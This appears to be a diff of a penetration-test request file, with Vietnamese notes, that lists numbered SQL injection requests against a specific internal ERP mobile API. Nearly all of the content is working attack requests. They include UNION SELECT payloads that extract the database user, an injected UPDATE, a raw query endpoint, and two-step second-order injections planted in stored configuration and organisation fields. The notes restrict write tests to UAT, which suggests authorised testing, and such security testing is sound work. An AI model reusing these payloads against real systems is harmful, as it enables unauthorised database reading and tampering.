@@ -1,5 +1,59 @@
-POST /ServiceMobile_V02/resources/textMarkSyncAction/getListDocumentSync HTTP/1.1
-Authorization: Bearer <JWT account thuộc config ERP>
+### INJ-03 — getFieldIdFromOrgPerform (kết quả = 1 số: độ dài USER)
+POST /ServiceMobile_V02/resources/missionAction/getFieldIdFromOrgPerform HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
 Content-Type: application/x-www-form-urlencoded
 
-data={"isCount":"0","isAutoDigitalSign":"1","appCode":"<PAYLOAD>"}&isSecurity=0
+data={"performIds":"-1) UNION SELECT LENGTH(USER) FROM dual -- "}&isSecurity=0
+
+### INJ-02 — getListGroup (trường name = tên user DB)
+POST /ServiceMobile_V02/resources/MissionReport/getListGroup HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
+Content-Type: application/x-www-form-urlencoded
+
+data={"sysCode":"('X') and 1=0 UNION SELECT USER,1,1 FROM dual WHERE 1=? OR 1=1 -- "}&isSecurity=0
+
+### INJ-12 — supportSystem (true/false, lành tính)
+POST /ServiceMobile_V02/resources/commentAction/supportSystem HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
+Content-Type: application/x-www-form-urlencoded
+
+data={"textId":"UPDATE SYSTEM_PARAMETER SET VALUE = VALUE WHERE 1=0"}&isSecurity=0
+
+### INJ-04 — updateAdditionalMeetingColumn  [CO GHI DU LIEU - chi UAT]
+POST /ServiceMobile_V02/resources/Meeting/updateAdditionalMeetingColumn HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
+Content-Type: application/x-www-form-urlencoded
+
+data={"meetingId":"<id lich hop test>","columnValues":{"NOTE = (SELECT USER FROM dual), CREATED_BY":"<id nguoi tao>"}}&isSecurity=0
+
+### INJ-01 — /query  [AUTH = session web, KHONG phai JWT; login /login truoc]
+POST /ServiceMobile_V02/resources/query HTTP/1.1
+Host: 10.30.132.82:8081
+Cookie: JSESSIONID=<session sau khi login OfficeController>
+Content-Type: application/x-www-form-urlencoded
+
+keyword=SELECT USER FROM dual&maxrecord=500
+
+### INJ-13 — put-param (second-order, 2 buoc) [CO GHI - UAT, khoi phuc gia tri goc]
+# Buoc 1: ghi payload (lay id qua GET /api/manager/get-lst-param)
+POST /ServiceMobile_V02/resources/api/manager/put-param/<id_LIST_SIGN_TIME> HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
+Content-Type: application/json
+
+{"code":"LIST_SIGN_TIME","module":"x","name":"x","value":"0) UNION SELECT NULL -- "}
+# Buoc 2: goi API doc config do (vd textAction/searchText) de payload chay
+
+### INJ-05 — addRolesDocType -> getDetailUserDocTypeRoleById (second-order, 2 buoc) [CO GHI - UAT, xoa ban ghi test]
+# Buoc 1: luu orgId payload
+POST /ServiceMobile_V02/resources/TypeConfigAction/addRolesDocType HTTP/1.1
+Host: 10.30.132.82:8081
+Authorization: Bearer <JWT>
+Content-Type: application/x-www-form-urlencoded
+
+data={"orgId":"0) UNION SELECT 1 AS sysOrganizationId, USER AS name FROM dual -- "}&isSecurity=0
+# Buoc 2: POST /TypeConfigAction/getDetailUserDocTypeRoleById voi storeDocumentRoleId vua tao -> truong name = user DB
